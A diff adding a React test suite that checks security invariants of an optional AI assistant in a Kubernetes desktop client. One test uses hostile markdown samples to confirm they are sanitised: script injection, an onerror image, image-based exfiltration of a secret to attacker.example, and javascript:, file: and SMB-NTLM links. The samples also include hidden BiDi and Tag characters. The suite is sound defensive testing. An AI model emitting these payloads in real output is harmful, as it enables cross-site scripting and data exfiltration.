@@ -1,0 +1,606 @@
+import { afterEach, describe, expect, it, vi } from 'vitest';
+import { act, fireEvent, render, screen, waitFor } from '@testing-library/react';
+import tauriConf from '../../src-tauri/tauri.conf.json';
+import defaultCaps from '../../src-tauri/capabilities/default.json';
+import { App } from '@/App';
+import { AiMarkdown } from '@/components/ai/AiMarkdown';
+import { AiSettingsSection } from '@/components/ai/AiSettingsSection';
+import { useAiSession } from '@/components/ai/useAiSession';
+import { MutationPreviewDialog } from '@/components/MutationPreviewDialog';
+import { resetApiClient, setApiClientForTesting, type IsakosoApi } from '@/api/client';
+import type {
+  ActionPreview,
+  AiProviderProfile,
+  AiSettings,
+  AiStreamEnvelope,
+  ContextInfo,
+  PreparedPromptManifest,
+} from '@/types/ipc';
+
+function defaultAiSettings(enabled = false): AiSettings {
+  return {
+    enabled,
+    defaultProfileId: enabled ? 'prof-1' : null,
+    includeEventsByDefault: true,
+    includeLogsByDefault: true,
+    includeYamlByDefault: true,
+    includeTopologyByDefault: true,
+    maxContextTokens: 8192,
+    defaultLogTailLines: 80,
+    defaultMaxEvents: 20,
+    defaultContextPolicy: 'ask',
+    scrubNetworkAndPii: false,
+    extraRedactedPrefixes: [],
+  };
+}
+
+function sampleProfile(): AiProviderProfile {
+  return {
+    id: 'prof-1',
+    name: 'Local Ollama',
+    preset: 'ollama',
+    baseUrl: 'http://127.0.0.1:11434/v1',
+    endpointClass: 'loopback',
+    model: 'qwen2.5:14b',
+    authMode: { mode: 'bearer' },
+    proxyMode: { mode: 'direct' },
+    structuredOutputMode: 'auto',
+    caCertPath: null,
+    allowInsecureLanHttp: false,
+    firstByteTimeoutSecs: 30,
+    maxOutputTokens: 1536,
+    temperature: 0.15,
+    isDefault: true,
+    hasApiKey: false,
+    keyLast4: null,
+    keyUpdatedAt: null,
+    createdAt: new Date().toISOString(),
+    updatedAt: new Date().toISOString(),
+  };
+}
+
+function buildMinimalMockApi(overrides: Partial<IsakosoApi> = {}): IsakosoApi {
+  const ctx: ContextInfo = {
+    id: 'ctx-1',
+    name: 'cluster-1',
+    clusterName: 'cluster-1',
+    server: 'https://127.0.0.1:6443',
+    defaultNamespace: 'default',
+    authMode: 'client-cert',
+    insecureTls: false,
+    sourcePath: '~/.kube/config',
+    isCurrent: true,
+    isDemo: false,
+    kubernetesVersion: 'v1.34.2',
+    connectionState: 'live',
+    lastContactAt: new Date().toISOString(),
+    lastError: null,
+  };
+  return {
+    setZoomLevel: async (z) => z,
+    getStartupMetrics: async () => 50,
+    listContexts: async () => [ctx],
+    enableDemoMode: async () => [ctx],
+    setDemoOffline: async () => ctx,
+    selectContext: async (id) => [
+      2,
+      ctx,
+      { contextId: id, enabled: false, enabledAt: null, expiresAt: null, reason: null },
+    ],
+    setNamespaceScope: async () => 3,
+    syncContext: async (id) => ({
+      contextId: id,
+      generation: 2,
+      scope: { kind: 'clusterScoped' },
+      state: 'live',
+      data: ctx,
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    listNamespaces: async (id, g) => ({
+      contextId: id,
+      generation: g,
+      scope: { kind: 'clusterScoped' },
+      state: 'live',
+      data: ['default'],
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    listApiResources: async (id, g) => ({
+      contextId: id,
+      generation: g,
+      scope: { kind: 'clusterScoped' },
+      state: 'live',
+      data: [],
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    listResources: async (id, g, _p, _a, scope) => ({
+      contextId: id,
+      generation: g,
+      scope,
+      state: 'live',
+      data: [],
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    getResourceDetail: async (target, g) => ({
+      contextId: target.contextId,
+      generation: g,
+      scope: { kind: 'clusterScoped' },
+      state: 'live',
+      data: null,
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    revealSecret: async () => 'secret',
+    listEvents: async (id, g, scope) => ({
+      contextId: id,
+      generation: g,
+      scope,
+      state: 'live',
+      data: [],
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    listHelmReleases: async (id, g, scope) => ({
+      contextId: id,
+      generation: g,
+      scope,
+      state: 'live',
+      data: { releases: [], decodeWarnings: [], modeLabel: 'View-only' },
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    listHelmRevisions: async () => [],
+    diffHelmRevisions: async () => ({
+      releaseName: 'rel',
+      namespace: 'default',
+      fromRevision: 1,
+      toRevision: 2,
+      fromChartVersion: '1.0',
+      toChartVersion: '1.1',
+      fromAppVersion: '1.0',
+      toAppVersion: '1.1',
+      valuesDiff: [],
+      resourceDiffs: [],
+      secretsRedactedCount: 0,
+    }),
+    getHomeOverview: async (id) => ({
+      contextId: id,
+      contextName: ctx.name,
+      isDemo: false,
+      kubernetesVersion: ctx.kubernetesVersion,
+      connectionState: 'live',
+      lastContactAt: ctx.lastContactAt,
+      nodesState: 'live',
+      nodesTotal: 1,
+      nodesReady: 1,
+      podsState: 'live',
+      podsTotal: 0,
+      podsRunning: 0,
+      podsFailing: 0,
+      podsPending: 0,
+      workloadsState: 'live',
+      workloadsTotal: 0,
+      workloadsDegraded: 0,
+      warningEvents: [],
+      recentActivity: [],
+      incidentCount: 0,
+      hygieneCount: 0,
+    }),
+    getDependencyGraph: async (id, g, scope) => ({
+      contextId: id,
+      generation: g,
+      scope,
+      state: 'live',
+      data: { contextId: id, scope, nodes: [], edges: [], layoutMs: 1 },
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    getIncidents: async (id, g, scope) => ({
+      contextId: id,
+      generation: g,
+      scope,
+      state: 'live',
+      data: [],
+      lastSuccessAt: ctx.lastContactAt,
+      error: null,
+      durationMs: 1,
+    }),
+    checkRbac: async (request) => ({
+      request,
+      verdict: { status: 'allowed' },
+      checkedAt: new Date().toISOString(),
+    }),
+    setWriteMode: async (contextId, enabled, reason) => ({
+      contextId,
+      enabled,
+      enabledAt: null,
+      expiresAt: null,
+      reason,
+    }),
+    getWriteMode: async (contextId) => ({
+      contextId,
+      enabled: false,
+      enabledAt: null,
+      expiresAt: null,
+      reason: null,
+    }),
+    previewMutation: async () => {
+      throw new Error('unused');
+    },
+    executeMutation: async () => ({
+      activityId: 'a1',
+      succeeded: true,
+      message: 'ok',
+      error: null,
+      updatedResourceVersion: '2',
+    }),
+    fetchPodLogs: async () => [],
+    startLogStream: async () => 'log-1',
+    stopLogStream: async () => {},
+    execPodCommand: async () => '',
+    startPortForward: async () => {
+      throw new Error('unused');
+    },
+    stopPortForward: async () => {},
+    listPortForwards: async () => [],
+    searchPalette: async () => [],
+    listActivity: async () => [],
+    listProjects: async () => [],
+    saveProject: async (p) => p,
+    deleteProject: async () => {},
+    loadPreferences: async () => ({
+      theme: 'light',
+      density: 'comfortable',
+      writeModeTimeoutMinutes: 15,
+      reducedMotion: false,
+      autoRefreshSeconds: 30,
+      zoomPercent: 100,
+      extraKubeconfigPaths: [],
+    }),
+    savePreferences: async (p) => p,
+    getDiagnosticsReport: async () => ({
+      appName: 'Ìṣàkóso',
+      appVersion: '0.1.0',
+      osInfo: 'windows',
+      kubectlDependencyRequired: false,
+      kubeconfigSources: [],
+      activeContexts: 1,
+      logDir: 'logs',
+      dataDir: 'data',
+      recentLogs: [],
+    }),
+    exportDiagnosticsBundle: async () => 'diag.zip',
+    getAiSettings: async () => defaultAiSettings(false),
+    saveAiSettings: async (s) => s,
+    listAiProfiles: async () => [],
+    saveAiProfile: async () => sampleProfile(),
+    deleteAiProfile: async () => {},
+    setAiProfileSecret: async () => ({ ...sampleProfile(), hasApiKey: true, keyLast4: '9999' }),
+    clearAiProfileSecret: async () => sampleProfile(),
+    listAiContextPolicies: async () => [],
+    setAiContextPolicy: async (contextId, policy, scrubNetworkAndPiiOverride) => ({
+      contextId,
+      policy,
+      scrubNetworkAndPiiOverride,
+      updatedAt: new Date().toISOString(),
+    }),
+    testAiConnection: async () => ({
+      state: 'live',
+      endpointClass: 'loopback',
+      normalizedBaseUrl: 'http://127.0.0.1:11434/v1',
+      resolvedHost: '127.0.0.1',
+      modelChecked: 'qwen2.5:14b',
+      modelsEndpointSupported: true,
+      chatProbeOk: true,
+      latencyMs: 8,
+      message: 'ok',
+      error: null,
+    }),
+    listAiModels: async () => ({
+      state: 'live',
+      models: [],
+      manualOverrideRecommended: true,
+      note: null,
+      error: null,
+      durationMs: 4,
+    }),
+    prepareAiPrompt: async () => {
+      throw new Error('unused');
+    },
+    sendAiPrompt: async () => 'stream-1',
+    cancelAiAnalysis: async () => {},
+    ...overrides,
+  };
+}
+
+afterEach(() => {
+  window.localStorage?.clear();
+  resetApiClient();
+});
+
+describe('Optional AI Integration security & UX invariants (ADR 0003)', () => {
+  it('renders zero AI UI outside Settings when unconfigured/disabled and makes zero AI network calls', async () => {
+    const testConnSpy = vi.fn();
+    const listModelsSpy = vi.fn();
+    const prepareSpy = vi.fn();
+    setApiClientForTesting(
+      buildMinimalMockApi({
+        testAiConnection: testConnSpy,
+        listAiModels: listModelsSpy,
+        prepareAiPrompt: prepareSpy,
+      }),
+    );
+
+    render(<App />);
+
+    await waitFor(() => {
+      expect(screen.getAllByText(/cluster-1/i).length).toBeGreaterThanOrEqual(1);
+    });
+
+    // Zero AI chrome on Home / Nav
+    expect(screen.queryByText(/Synthesize Incidents/i)).toBeNull();
+    expect(screen.queryByRole('tab', { name: /^AI$/i })).toBeNull();
+    expect(screen.queryByText(/AI Hypothesis/i)).toBeNull();
+
+    // Navigate to Incident Lens -> still zero AI buttons
+    fireEvent.click(screen.getByRole('button', { name: 'Incident Lens' }));
+    await waitFor(() => {
+      expect(screen.getByRole('heading', { name: /Incident Lens/i })).toBeTruthy();
+    });
+    expect(screen.queryByText(/Synthesize Incidents/i)).toBeNull();
+
+    // Zero outbound AI calls were made on startup or navigation
+    expect(testConnSpy).not.toHaveBeenCalled();
+    expect(listModelsSpy).not.toHaveBeenCalled();
+    expect(prepareSpy).not.toHaveBeenCalled();
+  });
+
+  it('AiMarkdown blocks XSS, images, javascript:/file:/SMB links, and strips BiDi/Tag characters', () => {
+    const hostile = [
+      '<script>window.__pwned=true</script>',
+      '<img src="https://evil.example/pixel.gif" onerror="alert(1)">',
+      '![exfil](https://attacker.example/leak?secret=123)',
+      '[click me](javascript:alert(1))',
+      '[local](file:///C:/Windows/win.ini)',
+      '[smb](\\\\attacker.example\\share\\ntlm)',
+      'Safe text \u202Etxet\u{E0041}\u{E0042} visible',
+    ].join('\n\n');
+
+    const { container } = render(<AiMarkdown markdown={hostile} />);
+    expect(container.querySelector('script')).toBeNull();
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.querySelector('iframe')).toBeNull();
+    expect(container.querySelector('svg')).toBeNull();
+    expect(container.querySelector('a')).toBeNull();
+    expect(container.textContent).toContain('[image blocked: exfil]');
+    expect(container.textContent).toContain('click me [blocked link]');
+    expect(container.textContent).toContain('local [blocked link]');
+    expect(container.textContent).toContain('smb [blocked link]');
+    expect(container.textContent).not.toContain('\u202E');
+    expect(container.textContent).not.toContain('\u{E0041}');
+  });
+
+  it('clears write-only API key input immediately after storing and never renders raw secret', async () => {
+    const setSecretSpy = vi.fn(async () => ({
+      ...sampleProfile(),
+      hasApiKey: true,
+      keyLast4: '9876',
+    }));
+    const refreshSpy = vi.fn(async () => {});
+    setApiClientForTesting(
+      buildMinimalMockApi({
+        setAiProfileSecret: setSecretSpy,
+      }),
+    );
+
+    const { container } = render(
+      <AiSettingsSection
+        contexts={[]}
+        settings={defaultAiSettings(true)}
+        profiles={[sampleProfile()]}
+        contextPolicies={[]}
+        onRefreshAiState={refreshSpy}
+      />,
+    );
+
+    const input = screen.getByLabelText('API key') as HTMLInputElement;
+    fireEvent.change(input, { target: { value: 'sk-super-secret-live-token-9876' } });
+    fireEvent.click(screen.getByRole('button', { name: 'Store key' }));
+
+    await waitFor(() => {
+      expect(setSecretSpy).toHaveBeenCalledWith('prof-1', 'sk-super-secret-live-token-9876');
+    });
+    expect(input.value).toBe('');
+    expect(container.textContent).not.toContain('sk-super-secret-live-token-9876');
+  });
+
+  it('drops stale (contextId, generation) SSE chunks and cancels active streams on context switch', async () => {
+    let capturedEmit: ((env: AiStreamEnvelope) => void) | null = null;
+    const cancelSpy = vi.fn(async () => {});
+
+    const manifest: PreparedPromptManifest = {
+      manifestId: 'man-1',
+      contextId: 'ctx-a',
+      contextName: 'Cluster A',
+      generation: 5,
+      taskKind: 'diagnoseIncident',
+      profileId: 'prof-1',
+      profileName: 'Local Ollama',
+      model: 'qwen2.5',
+      endpointHost: '127.0.0.1',
+      endpointClass: 'loopback',
+      allowInsecureLanHttp: false,
+      egressPolicy: 'allow',
+      isProductionContext: false,
+      scrubNetworkAndPii: false,
+      userPromptRedacted: 'Explain',
+      attachments: [],
+      totalBytes: 100,
+      estimatedTokens: 32,
+      maxContextTokens: 8192,
+      redactionStats: {
+        secretsBlocked: 0,
+        envValues: 0,
+        jwts: 0,
+        vendorKeys: 0,
+        pemBlocks: 0,
+        urlCreds: 0,
+        headers: 0,
+        highEntropy: 0,
+        ipsHostsPii: 0,
+        strippedK8sFields: 0,
+      },
+      warnings: [],
+      createdAt: new Date().toISOString(),
+    };
+
+    setApiClientForTesting(
+      buildMinimalMockApi({
+        prepareAiPrompt: async () => manifest,
+        sendAiPrompt: async (_mid, onEvent) => {
+          capturedEmit = onEvent;
+          return 'stream-xyz';
+        },
+        cancelAiAnalysis: cancelSpy,
+      }),
+    );
+
+    function Harness({ ctxId, gen }: { ctxId: string; gen: number }) {
+      const session = useAiSession(ctxId, gen);
+      return (
+        <div>
+          <button
+            type="button"
+            onClick={() =>
+              void session.prepare({
+                contextId: ctxId,
+                generation: gen,
+                taskKind: 'diagnoseIncident',
+                userPrompt: 'Explain',
+                attachments: [],
+              })
+            }
+          >
+            Start
+          </button>
+          <div data-testid="stream-text">{session.state.streamText}</div>
+        </div>
+      );
+    }
+
+    const { rerender } = render(<Harness ctxId="ctx-a" gen={5} />);
+    fireEvent.click(screen.getByRole('button', { name: 'Start' }));
+
+    await waitFor(() => {
+      expect(capturedEmit).not.toBeNull();
+    });
+
+    // Matching chunk accepted; stale context & generation chunks MUST be dropped
+    act(() => {
+      capturedEmit!({
+        streamId: 'stream-xyz',
+        manifestId: 'man-1',
+        contextId: 'ctx-a',
+        generation: 5,
+        seq: 1,
+        payload: { type: 'delta', text: 'Valid chunk. ' },
+      });
+      capturedEmit!({
+        streamId: 'stream-xyz',
+        manifestId: 'man-1',
+        contextId: 'ctx-OTHER',
+        generation: 5,
+        seq: 2,
+        payload: { type: 'delta', text: 'LEAKED_OTHER_CTX' },
+      });
+      capturedEmit!({
+        streamId: 'stream-xyz',
+        manifestId: 'man-1',
+        contextId: 'ctx-a',
+        generation: 4,
+        seq: 3,
+        payload: { type: 'delta', text: 'LEAKED_STALE_GEN' },
+      });
+    });
+
+    await waitFor(() => {
+      expect(screen.getByTestId('stream-text').textContent).toBe('Valid chunk. ');
+    });
+
+    // Switching context cancels active stream immediately and clears volatile text
+    rerender(<Harness ctxId="ctx-b" gen={6} />);
+    await waitFor(() => {
+      expect(cancelSpy).toHaveBeenCalledWith('stream-xyz');
+      expect(screen.getByTestId('stream-text').textContent).toBe('');
+    });
+  });
+
+  it('MutationPreviewDialog shows Source: AI Draft badge and security warnings', () => {
+    const preview: ActionPreview = {
+      previewId: 'prev-1',
+      contextId: 'ctx-1',
+      target: {
+        contextId: 'ctx-1',
+        apiVersion: 'apps/v1',
+        kind: 'Deployment',
+        plural: 'deployments',
+        namespace: 'payments',
+        name: 'checkout-api',
+        uid: 'u1',
+        resourceVersion: '1',
+      },
+      mutationKind: 'applyYaml',
+      summary: "Apply YAML for Deployment 'checkout-api'",
+      impactLines: ['Applies manifest'],
+      diffLines: [],
+      securityWarnings: ["Container 'api' sets securityContext.privileged: true."],
+      dryRunPassed: true,
+      dryRunMessage: 'Passed',
+      rbacVerdict: { status: 'allowed' },
+      writeModeActive: true,
+      isNoop: false,
+      requiresTypedConfirmation: true,
+      blockedReason: null,
+      canExecute: true,
+    };
+
+    render(
+      <MutationPreviewDialog
+        preview={preview}
+        aiAttribution="127.0.0.1/qwen2.5"
+        executing={false}
+        executionError={null}
+        onCancel={() => {}}
+        onConfirm={async () => {}}
+      />,
+    );
+
+    expect(screen.getByText(/Source: AI Draft/i)).toBeTruthy();
+    expect(screen.getByText(/securityContext\.privileged: true/i)).toBeTruthy();
+  });
+
+  it('keeps Tauri CSP and capabilities strictly locked against WebView2 egress and shell/http/fs plugins', () => {
+    const csp: string = tauriConf.app.security.csp;
+    expect(tauriConf.app.withGlobalTauri).toBe(false);
+    expect(csp).toContain('connect-src ipc: http://ipc.localhost https://ipc.localhost');
+    expect(csp).toContain("img-src 'self' asset: https://asset.localhost data: blob:");
+    expect(csp).not.toContain('connect-src *');
+    expect(csp).not.toContain('https://api.openai.com');
+
+    const perms: string[] = defaultCaps.permissions;
+    for (const forbidden of ['http:', 'shell:', 'fs:', 'opener:']) {
+      expect(perms.some((p) => p.includes(forbidden))).toBe(false);
+    }
+  });
+});
